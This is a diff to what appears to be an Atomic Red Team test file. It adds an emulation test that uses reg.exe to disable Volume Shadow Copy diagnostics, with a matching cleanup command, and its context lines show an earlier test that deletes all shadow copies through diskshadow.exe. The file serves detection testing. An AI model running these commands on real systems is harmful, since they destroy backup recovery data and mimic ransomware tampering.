@@ -209,3 +209,17 @@ atomic_tests:
       "delete shadows all" | diskshadow.exe
     name: powershell
     elevation_required: true
+- name: Disable Volume Shadow Copy Diagnostics via VSS Diag Registry Key
+  description: |
+    Sets the default value of HKLM\SYSTEM\CurrentControlSet\Services\VSS\Diag to "Disabled" with reg.exe, a change seen in
+    ransomware scripts that tamper with the Volume Shadow Copy service before deleting backups.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\VSS\Diag" /ve /t REG_SZ /d Disabled /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Services\VSS\Diag" /ve /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
